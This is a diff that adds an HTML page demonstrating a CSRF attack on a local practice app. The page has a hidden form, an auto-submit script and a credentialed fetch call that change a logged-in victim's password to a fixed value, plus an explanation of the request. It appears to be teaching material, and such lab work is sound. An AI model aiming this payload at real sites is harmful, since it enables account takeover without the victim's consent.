@@ -1,0 +1,138 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF Attack - Change Password</title>
+    <style>
+        body { font-family: Arial; max-width: 800px; margin: 40px auto; padding: 20px; }
+        .attack-box { background: #ffe6e6; border: 2px solid #ff4444; padding: 20px; margin: 20px 0; }
+        .success { color: green; }
+        .danger { color: red; font-weight: bold; }
+        button { padding: 10px 20px; margin: 5px; cursor: pointer; }
+        pre { background: #333; color: #0f0; padding: 15px; overflow-x: auto; }
+    </style>
+</head>
+<body>
+    <h1> CSRF Attack Demonstration</h1>
+    <p>This page simulates a malicious website performing CSRF attack.</p>
+    
+    <div class="attack-box">
+        <h2 class="danger"> MALICIOUS WEBSITE</h2>
+        <p>If the victim visits this page while logged into the vulnerable site, 
+        their password will be changed to <strong>Sami_53123</strong> without their consent.</p>
+        
+        <div id="attackForm" style="display: none;">
+            <!-- Hidden form targeting the vulnerable endpoint -->
+            <form id="csrfForm" 
+                  action="http://localhost:8000/csrf/change-password/" 
+                  method="POST">
+                <input type="hidden" name="new_password" value="Sami_53123">
+                <input type="hidden" name="confirm_password" value="Sami_53123">
+            </form>
+        </div>
+        
+        <button onclick="launchAttack()" style="background: #ff4444; color: white;">
+             Launch CSRF Attack
+        </button>
+        
+        <button onclick="simulateVictim()" style="background: #4444ff; color: white;">
+             Simulate Victim Visit
+        </button>
+        
+        <div id="result" style="margin-top: 20px; padding: 10px; background: #f0f0f0;"></div>
+    </div>
+    
+    <h3>How This Attack Works:</h3>
+    <ol>
+        <li>Victim logs into vulnerable site (gets session cookie)</li>
+        <li>Victim visits this malicious page</li>
+        <li>JavaScript auto-submits form to vulnerable site</li>
+        <li>Browser sends session cookie with request (same-origin policy)</li>
+        <li>Server processes as legitimate request ---> Password changed!</li>
+    </ol>
+    
+    <h3>Attack Code:</h3>
+    <pre>
+&lt;form id="csrfForm" 
+      action="http://localhost:8000/csrf/change-password/" 
+      method="POST"&gt;
+    &lt;input type="hidden" name="new_password" value="Sami_53123"&gt;
+    &lt;input type="hidden" name="confirm_password" value="Sami_53123"&gt;
+&lt;/form&gt;
+&lt;script&gt;
+    document.getElementById('csrfForm').submit();
+&lt;/script&gt;
+    </pre>
+    
+    <h3>HTTP Request Analysis:</h3>
+    <pre>
+POST /csrf/change-password/ HTTP/1.1
+Host: localhost:8000
+Content-Type: application/x-www-form-urlencoded
+Cookie: sessionid=abc123...  <-- Browser automatically includes!
+
+new_password=Sami_53123&confirm_password=Sami_53123
+
+VULNERABILITY: No CSRF token parameter required!
+    </pre>
+
+    <h3>📊 Database Verification:</h3>
+    <p>After attack, check database at:</p>
+    <ul>
+        <li><a href="http://localhost:5556" target="_blank">SQLite Web Viewer</a> → core_userprofile table</li>
+        <li><a href="/accounts/database-view/" target="_blank">Database Viewer Page</a></li>
+    </ul>
+    <p>Look for <code>raw_password</code> field changed to "Sami_53123"</p>
+    
+    <script>
+        function launchAttack() {
+            const form = document.getElementById('csrfForm');
+            
+            fetch(form.action, {
+                method: 'POST',
+                body: new URLSearchParams({
+                    'new_password': 'Sami_53123',
+                    'confirm_password': 'Sami_53123'
+                }),
+                credentials: 'include',  // This sends cookies!
+                mode: 'cors'
+            })
+            .then(response => response.text())
+            .then(html => {
+                document.getElementById('result').innerHTML = 
+                    '<h3 class="success"> Attack Successful!</h3>' +
+                    '<div style="border: 1px solid #ccc; padding: 10px; background: white;">' + 
+                    html + 
+                    '</div>';
+            })
+            .catch(error => {
+                document.getElementById('result').innerHTML = 
+                    '<h3 class="danger"> Attack Failed</h3>' +
+                    '<p>Error: ' + error.message + '</p>' +
+                    '<p>Make sure you are logged into <a href="http://localhost:8000" target="_blank">vulnerable site</a></p>';
+            });
+        }
+        
+        function simulateVictim() {
+            document.getElementById('result').innerHTML = 
+                '<p>Simulating victim behavior...</p>' +
+                '<p>1. Opening vulnerable site in iframe...</p>';
+            
+            // Create iframe to simulate logged-in victim
+            const iframe = document.createElement('iframe');
+            iframe.src = 'http://localhost:8000';
+            iframe.style.width = '100%';
+            iframe.style.height = '300px';
+            iframe.style.border = '1px solid #ccc';
+            document.getElementById('result').appendChild(iframe);
+            
+            setTimeout(() => {
+                document.getElementById('result').innerHTML += 
+                    '<p>2. Victim is logged in (session cookie exists)</p>' +
+                    '<p>3. Launching attack in 2 seconds...</p>';
+                
+                setTimeout(launchAttack, 2000);
+            }, 1000);
+        }
+    </script>
+</body>
+</html>
